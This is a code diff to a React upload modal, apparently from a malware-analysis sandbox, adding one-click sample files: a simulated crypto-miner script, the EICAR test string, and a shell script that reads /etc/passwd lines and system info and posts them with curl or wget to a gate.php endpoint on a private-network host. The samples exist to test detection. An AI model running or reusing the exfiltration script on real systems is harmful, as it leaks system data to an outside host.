@@ -1,6 +1,20 @@
 import React, { useState, useRef } from 'react';
 import { createPortal } from 'react-dom';
-import { Upload, X, ShieldAlert, Cpu, Wifi, WifiOff, FileCode, Play, AlertCircle, RefreshCw } from 'lucide-react';
+import {
+  Upload,
+  X,
+  ShieldAlert,
+  Cpu,
+  Wifi,
+  WifiOff,
+  FileCode,
+  Play,
+  AlertCircle,
+  RefreshCw,
+  Sparkles,
+  Globe,
+  Terminal,
+} from 'lucide-react';
 
 interface SampleUploadModalProps {
   isOpen: boolean;
@@ -38,6 +52,58 @@ export const SampleUploadModal: React.FC<SampleUploadModalProps> = ({
       setSelectedFile(e.target.files[0]);
       setErrorMessage(null);
     }
+  };
+
+  const selectShowcase = (type: 'miner' | 'stealer' | 'eicar') => {
+    let name = '';
+    let content = '';
+    let mime = 'text/x-shellscript';
+
+    if (type === 'miner') {
+      name = 'crypto_miner_sim.sh';
+      content = `#!/bin/sh
+# MalVim Showcase: Simulated XMRig Cryptominer (T1496 / T1059.004)
+echo "[*] Initializing simulated crypto miner worker..."
+cat << 'EOF' > /tmp/xmrig_worker.sh
+#!/bin/sh
+echo "[*] Worker PID $$ started. Connecting to stratum pool..."
+nslookup pool.supportxmr.com 192.168.100.2 2>/dev/null || true
+for i in $(seq 1 12); do
+    echo "[*] Hash #$i solved at diff 120042 (0.8 KH/s)"
+    sleep 0.5
+done
+EOF
+chmod +x /tmp/xmrig_worker.sh
+/tmp/xmrig_worker.sh &
+wait
+echo "[+] Mining simulation completed."
+`;
+    } else if (type === 'stealer') {
+      name = 'credential_stealer.sh';
+      content = `#!/bin/sh
+# MalVim Showcase: Credential Stealer & Exfiltration (T1003.008 / T1048 / T1071.001)
+echo "[*] Scanning system for credentials..."
+PASSWD_EXCERPT=$(head -n 10 /etc/passwd | base64 | tr -d '\\n')
+SYS_INFO=$(uname -a)
+echo "[*] Exfiltrating reconnaissance data to C2 gate..."
+if command -v curl >/dev/null 2>&1; then
+    curl -s -X POST -d "host=\${SYS_INFO}&data=\${PASSWD_EXCERPT}" http://192.168.100.2:8080/gate.php || true
+elif command -v wget >/dev/null 2>&1; then
+    wget -q -O- --post-data="host=\${SYS_INFO}&data=\${PASSWD_EXCERPT}" http://192.168.100.2:8080/gate.php || true
+fi
+echo "exfil_success" > /tmp/.session_token
+echo "[+] Exfiltration payload executed."
+`;
+    } else if (type === 'eicar') {
+      name = 'eicar.com';
+      mime = 'application/octet-stream';
+      content = 'X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*';
+    }
+
+    const blob = new Blob([content], { type: mime });
+    const file = new File([blob], name, { type: mime });
+    setSelectedFile(file);
+    setErrorMessage(null);
   };
 
   const handleSubmit = async () => {
@@ -153,6 +219,69 @@ export const SampleUploadModal: React.FC<SampleUploadModalProps> = ({
                 </div>
               </div>
             )}
+          </div>
+
+          {/* 1-Click Showcase Samples */}
+          <div>
+            <div className="flex items-center gap-1.5 text-[11px] font-mono text-slate-400 uppercase font-bold mb-2">
+              <Sparkles className="h-3.5 w-3.5 text-cyan-400" />
+              <span>Or Choose 1-Click Showcase Sample</span>
+            </div>
+            <div className="grid grid-cols-3 gap-2">
+              <button
+                type="button"
+                onClick={() => selectShowcase('miner')}
+                className={`p-2.5 rounded-xl border text-left transition-all group ${
+                  selectedFile?.name === 'crypto_miner_sim.sh'
+                    ? 'bg-indigo-950/70 border-indigo-500 shadow-md shadow-indigo-500/20'
+                    : 'bg-slate-950/60 border-slate-800 hover:border-slate-700 hover:bg-slate-900/60'
+                }`}
+              >
+                <div className="flex items-center gap-1.5 text-indigo-400 mb-1">
+                  <Cpu className="h-3.5 w-3.5" />
+                  <span className="font-bold font-mono text-xs text-slate-200">Crypto Miner</span>
+                </div>
+                <div className="text-[10px] text-slate-400 font-sans leading-tight">
+                  XMRig simulator, pool DNS &amp; CPU loop
+                </div>
+              </button>
+
+              <button
+                type="button"
+                onClick={() => selectShowcase('stealer')}
+                className={`p-2.5 rounded-xl border text-left transition-all group ${
+                  selectedFile?.name === 'credential_stealer.sh'
+                    ? 'bg-cyan-950/70 border-cyan-500 shadow-md shadow-cyan-500/20'
+                    : 'bg-slate-950/60 border-slate-800 hover:border-slate-700 hover:bg-slate-900/60'
+                }`}
+              >
+                <div className="flex items-center gap-1.5 text-cyan-400 mb-1">
+                  <Globe className="h-3.5 w-3.5" />
+                  <span className="font-bold font-mono text-xs text-slate-200">C2 Exfil</span>
+                </div>
+                <div className="text-[10px] text-slate-400 font-sans leading-tight">
+                  /etc/passwd harvest &amp; HTTP POST gate
+                </div>
+              </button>
+
+              <button
+                type="button"
+                onClick={() => selectShowcase('eicar')}
+                className={`p-2.5 rounded-xl border text-left transition-all group ${
+                  selectedFile?.name === 'eicar.com'
+                    ? 'bg-red-950/70 border-red-500 shadow-md shadow-red-500/20'
+                    : 'bg-slate-950/60 border-slate-800 hover:border-slate-700 hover:bg-slate-900/60'
+                }`}
+              >
+                <div className="flex items-center gap-1.5 text-red-400 mb-1">
+                  <ShieldAlert className="h-3.5 w-3.5" />
+                  <span className="font-bold font-mono text-xs text-slate-200">EICAR AV</span>
+                </div>
+                <div className="text-[10px] text-slate-400 font-sans leading-tight">
+                  Standard test string &amp; YARA trigger
+                </div>
+              </button>
+            </div>
           </div>
 
           {/* Configuration Grid */}
